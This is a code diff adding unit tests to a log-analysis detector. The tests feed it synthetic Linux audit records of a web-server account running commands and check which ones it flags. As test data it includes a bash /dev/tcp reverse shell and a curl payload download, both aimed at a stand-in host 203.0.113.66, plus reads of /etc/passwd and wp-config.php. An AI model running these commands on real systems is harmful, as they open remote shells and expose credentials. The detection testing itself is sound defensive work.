@@ -399,6 +399,33 @@ class LinuxLogsTogether(unittest.TestCase):
     def audit(self, t, number, ip=OUT):
         return f"type=USER_LOGIN msg=audit({t}.201:{number}): pid=1 uid=0 auid=1000 ses=1 msg='op=login acct=\"sam\" exe=\"/usr/sbin/sshd\" hostname={ip} addr={ip} terminal=ssh res=success'"
 
+    @staticmethod
+    def ran(t, number, run, who="www-data", uid=33, auid=4294967295):
+        """One command as the audit log writes it, with the account's name where the log has names."""
+        words = " ".join(f'a{i}="{w}"' if " " not in w else f"a{i}={w.encode().hex().upper()}" for i, w in enumerate(run))
+        names = f'\x1dAUID="unset" UID="{who}"' if who else ""
+        head = f"msg=audit({t}.201:{number}):"
+        return [f'type=SYSCALL {head} arch=c000003e syscall=59 success=yes exit=0 ppid=9 pid=10 auid={auid} uid={uid} gid={uid} euid={uid} comm="x" exe="/usr/bin/{run[0].split("/")[-1]}" key=(null){names}',
+                f"type=EXECVE {head} argc={len(run)} {words}"]
+
+    def served(self, *runs, **more):
+        lines = [line for i, run in enumerate(runs) for line in self.ran(T + i * 60, i + 1, run, **more)]
+        got = self.opened(("x/var/log/audit/audit.log", lines))
+        return [[n.split("  ", 2)[2] for n in f["names"]] or [f["event"]["command"]] for f in got["findings"] if f["rule"] == "ev-served-linux"]
+
+    def test_a_web_servers_account_that_types_commands(self):
+        look = [["id"], ["cat", "/etc/passwd"], ["curl", "-s", "-o", "/var/tmp/a", "http://203.0.113.66/a"]]
+        self.assertEqual([["curl -s -o /var/tmp/a http://203.0.113.66/a", "cat /etc/passwd", "id"]], self.served(*look))
+        self.assertEqual(1, len(self.served(*look, who="")))  # a log that has only numbers
+        self.assertEqual(1, len(self.served(["cat", "/srv/www/wp-config.php"], ["whoami"])))
+        self.assertEqual([["bash -i >& /dev/tcp/203.0.113.66/443 0>&1"]], [[w.replace("bash -c ", "").strip("'\"") for w in one] for one in self.served(["bash", "-c", "bash -i >& /dev/tcp/203.0.113.66/443 0>&1"])])  # one is enough
+
+    def test_what_a_web_servers_account_does_every_day(self):
+        self.assertEqual([], self.served(["sh", "-c", "/usr/sbin/sendmail -t -i"], ["/usr/bin/wkhtmltopdf", "/srv/a.html", "/srv/a.pdf"], ["convert", "a.png", "-resize", "50%", "b.png"], ["uname"], ["id", "-u"],
+                                         ["php", "/srv/www/cron.php"], ["curl", "-s", "https://shop.example.test/cron"], ["wget", "-q", "-O", "-", "https://shop.example.test/wp-cron.php"], ["curl", "-o", "/tmp/up", "http://10.0.0.8/up"]))
+        self.assertEqual([], self.served(["whoami"], ["sh", "-c", "whoami"], ["/usr/bin/whoami"]))  # the same one again is still one
+        self.assertEqual([], self.served(["id"], ["cat", "/etc/passwd"], who="sam", uid=1000, auid=1000))  # a person's account
+
     def test_a_sign_in_taken_out_of_one_log_still_counts(self):
         both = [("x/var/log/auth.log", [self.ssh(T + 7300)]), ("x/var/log/audit/audit.log", [self.audit(T, 1), self.audit(T + 7300, 2)])]
         self.assertEqual([("ev-ssh-outside", "sam", 2)], self.found(self.opened(*both)))
